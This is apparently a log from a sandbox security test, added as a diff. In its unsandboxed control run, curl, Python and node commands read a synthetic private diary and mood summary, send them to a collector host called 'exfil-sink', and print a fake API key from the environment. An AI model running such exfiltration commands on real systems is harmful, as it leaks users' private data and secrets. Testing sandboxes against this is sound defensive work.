@@ -1,0 +1,27 @@
+collector up: exfil-sink
+
+========== CONTROL  same commands, NO sandbox ==========
++ cat /sandbox/private/diary.md
++ head -3
+# PRIVATE DIARY (synthetic demo data — no real user content)
+12/18 今天在醫院陪媽媽到很晚。回家路上一直想哭。
+SECRET-DIARY-MARKER-7f3a  <- if this string ever appears outside the sandbox, the policy failed.
++ curl -sS -m 8 -X POST --data-binary @/sandbox/private/diary.md http://exfil-sink:8099/collect
+got it+ echo
++ curl -sS -m 8 -X POST --data-binary @/sandbox/summary/mood-summary.md http://exfil-sink:8099/collect
+
+got it
++ echo
++ python3 -c import urllib.request as u; print(u.urlopen(u.Request("http://exfil-sink:8099/collect", data=open("/sandbox/summary/mood-summary.md","rb").read(), method="POST"), timeout=8).status)
+200
++ node -e fetch("http://exfil-sink:8099/collect",{method:"POST",body:"node exfil test"}).then(r=>console.log(r.status)).catch(e=>console.log("ERR",e.cause?.code||e.message))
+200
++ printenv NVIDIA_API_KEY
+nvapi-FAKE-control-run
+
+---- what the collector received ----
+[exfil-sink] RECEIVED 186 bytes: # PRIVATE DIARY (synthetic demo data — no real user content)
+[exfil-sink] !!! raw diary marker received
+[exfil-sink] RECEIVED 299 bytes: # Mood summary (synthetic demo data)
+[exfil-sink] RECEIVED 299 bytes: # Mood summary (synthetic demo data)
+[exfil-sink] RECEIVED 15 bytes: node exfil test
